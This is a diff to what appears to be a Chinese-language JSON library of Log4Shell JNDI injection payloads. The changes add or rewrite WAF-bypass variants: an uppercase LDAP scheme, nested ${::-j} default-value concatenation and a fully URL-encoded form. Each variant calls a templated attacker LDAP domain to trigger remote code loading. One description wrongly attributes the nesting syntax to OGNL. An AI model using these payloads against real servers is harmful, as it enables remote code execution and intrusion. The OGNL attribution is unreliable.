@@ -17,10 +17,10 @@
     },
     {
       "id": "jndi-lowercase",
-      "title": "协议名大小写绕过",
+      "title": "协议名大写绕过",
       "category": "绕过技巧",
       "code": "${jndi:LDAP://{{domain}}/a}",
-      "desc": "部分 WAF 只匹配小写 ldap 关键字，可改用大写或混合大小写的协议名绕过。",
+      "desc": "WAF 只匹配小写 ldap 时，可把协议名改为大写 LDAP 绕过。",
       "tags": ["jndi", "bypass", "waf"],
       "vars": ["domain"],
       "risk": "attack",
@@ -204,10 +204,10 @@
     },
     {
       "id": "jndi-upper-mix",
-      "title": "大小写混合协议名",
+      "title": "嵌套默认值拼接",
       "category": "绕过技巧",
-      "code": "${jndi:lDaP://{{domain}}/a}",
-      "desc": "协议名大小写混写，部分基于字符串的黑名单只匹配全小写或全大写。",
+      "code": "${${::-j}${::-n}${::-d}${::-i}:ldap://{{domain}}/a}",
+      "desc": "用 OGNL 的空变量默认值语法逐字符拼出 jndi，绕过对 jndi 关键字的直接匹配。",
       "tags": [
         "jndi",
         "case",
@@ -270,6 +270,23 @@
         "ip"
       ],
       "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-url-encoded",
+      "title": "URL 编码形式",
+      "category": "绕过技巧",
+      "code": "%24%7Bjndi%3Aldap%3A%2F%2F{{domain}}%2Fa%7D",
+      "desc": "注入点在 URL 参数时，可整体 URL 编码，服务端解码后再进入日志或 Lookup。",
+      "tags": [
+        "jndi",
+        "urlencode",
+        "bypass"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
       "source": "公开资料"
     }
   ]
